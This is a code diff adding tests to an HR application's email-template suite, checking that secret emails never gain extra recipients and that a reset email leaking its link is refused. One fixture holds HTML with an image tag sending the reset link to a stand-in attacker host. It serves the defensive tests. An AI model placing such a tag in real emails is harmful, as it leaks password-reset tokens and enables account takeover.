@@ -119,12 +119,31 @@ describe.skipIf(!enabled)("Email templates and invites", () => {
     await expect(save("leave-approved", {}, { ...actor, sandbox: { name: "x" } } as unknown as Actor)).rejects.toThrow("sandbox")
   })
 
-  it("never adds people to a secret email, even when the database says so", async () => {
-    await db.emailTemplate.create({ data: { orgId, event: "password-code", toPeople: ["hr"], ccPeople: ["email:spy@example.test"], updatedById: user.sam } })
-    await (await import("@/server/emails")).sendEmail(orgId, "password-code", { to: { email: at("esha"), firstName: "Esha" }, vars: { code: "123456", minutes: "15" } })
+  it("does not publish a reset email that shows its link to another site, and never sends one", async () => {
+    const steal = { ...newBlock("html"), html: '<img src="https://attacker.example/r.png?l={{link}}"><a href="{{link}}">Reset</a>' } as Block
+    const t = await drafted("reset-link", "Reset", design(steal))
+    await expect(t.publishDesign(actor, t.id, t.rev)).rejects.toThrow("another website")
+    // Published before this rule existed: the original is sent instead
+    await db.emailDesign.update({ where: { id: t.id }, data: { publishedRev: t.rev, publishedSubject: "Reset", publishedDesign: design(steal) as object } })
+    await db.emailTemplate.create({ data: { orgId, event: "reset-link", designId: t.id, updatedById: user.sam } })
+    const log = vi.spyOn(console, "error").mockImplementation(() => {})
+    await (await import("@/server/emails")).sendEmail(orgId, "reset-link", { to: { email: at("esha"), firstName: "Esha" }, vars: { link: "https://hrms.example.test/reset-password?token=SECRET", minutes: "30" } })
+    log.mockRestore()
+    expect(last().html).not.toContain("attacker.example")
+    expect(last().html).toContain('href="https://hrms.example.test/reset-password?token=SECRET"')
+    await t.deleteDesign(actor, t.id)
+  })
+
+  it.each(["password-code", "invite-link", "candidate-link"])("never adds people to a secret email, even when the database says so: %s", async (event) => {
+    await expect(save(event, { cc: ["email:outsider@example.com"] })).rejects.toThrow("Nobody can be added")
+    await expect(save(event, { to: ["manager"] })).rejects.toThrow("Nobody can be added")
+    await db.emailTemplate.deleteMany({ where: { orgId, event } })
+    await db.emailTemplate.create({ data: { orgId, event, toPeople: ["hr"], ccPeople: ["email:spy@example.test"], updatedById: user.sam } })
+    expect((await (await load()).eventPage(actor, event)).view).toMatchObject({ to: [], cc: [] })
+    await (await import("@/server/emails")).sendEmail(orgId, event, { to: { email: at("esha"), firstName: "Esha" }, vars: { code: "123456", minutes: "15", days: "7", link: "https://hrms.example.test/x" } })
     expect(last().to).toBe(at("esha"))
     expect(last().cc).toBeUndefined()
-    await db.emailTemplate.deleteMany({ where: { orgId, event: "password-code" } })
+    await db.emailTemplate.deleteMany({ where: { orgId, event } })
   })
 
   it("sends a template only once it is published, and the published version while it is edited again", async () => {
